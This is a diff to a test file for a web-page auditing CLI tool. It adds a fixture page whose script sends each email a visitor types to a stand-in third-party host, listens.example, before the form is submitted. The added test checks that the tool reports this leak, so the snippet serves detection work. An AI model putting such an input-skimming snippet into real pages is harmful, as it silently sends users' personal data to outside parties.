@@ -122,6 +122,7 @@ before(async () => {
     if (req.url === '/shelf') return res.end('<!doctype html><html lang="en"><title>Shelf</title><div id="app"></div><script>localStorage.setItem("seen", "1"); app.innerHTML = "<h1>Shelf</h1><p>Oolong</p>";</script></html>');
     if (req.url === '/count') return res.end('<!doctype html><html lang="en"><title>Count</title><h1>Count</h1><p id="all"></p><button id="more" aria-expanded="false" aria-controls="box">Details</button><div id="box" hidden>Grown in Japan</div><script>const number = document.createTextNode("0"); all.append(number, document.createTextNode(" open")); more.onclick = () => { box.hidden = !box.hidden; more.ariaExpanded = String(!box.hidden); number.data = box.hidden ? "0" : "1"; };</script></html>');
     if (req.url === '/cards') return res.end('<!doctype html><html lang="en"><title>Cards</title><h1>Cards</h1><ul><li style="cursor: pointer" onclick="location.href = `/text`"><b>Oolong</b> <span>5</span></li></ul></html>');
+    if (req.url === '/listens') return res.end('<!doctype html><html lang="en"><title>News</title><h1>News</h1><label>Email <input type="email" id="mail" autocomplete="email"></label><script src="https://listens.example/x.js"></script><script>mail.onchange = () => { fetch("https://listens.example/e", { method: "POST", mode: "no-cors", body: mail.value }).catch(() => {}); };</script></html>');
     if (req.url === '/people') return res.end('<!doctype html><html lang="en"><title>Join</title><h1>Join</h1><label>Full name <input autocomplete="name" pattern="[A-Za-z ]+"></label></html>');
     if (req.url === '/amount') return res.end('<!doctype html><html lang="en"><title>Offer</title><h1>Offer</h1><label>Price <input id="p" inputmode="decimal"></label><p id="out">0</p><script>p.oninput = () => { out.textContent = `You get ${2 * p.value}`; };</script></html>');
     if (req.url === '/film') return res.end('<!doctype html><html lang="en"><title>Film</title><h1>Film</h1><p>It takes 120 seconds</p></html>');
@@ -340,6 +341,12 @@ test('suggest opens another part of an app in a tab from before a release', asyn
   const { code, out } = await cli('suggest', `${base}/app`, '--out', await mkdtemp(join(tmpdir(), 'suggest-')));
   assert.equal(code, 1, out);
   assert.match(out, /"Sales" in a tab from before a release: a tab that was open during a release breaks: the server no longer has "\/part\.js", and nothing happens/);
+});
+
+test('suggest listens who gets what is typed, on a page with a script of another site', async () => {
+  const { code, out } = await cli('suggest', `${base}/listens`, '--out', await mkdtemp(join(tmpdir(), 'suggest-')));
+  assert.equal(code, 1, out);
+  assert.match(out, /who gets what is typed before it is sent: what people type goes out before they send it:\n\s*listens\.example\/e gets "Email" <input#mail>/);
 });
 
 test('suggest looks at a page without its trackers', async () => {
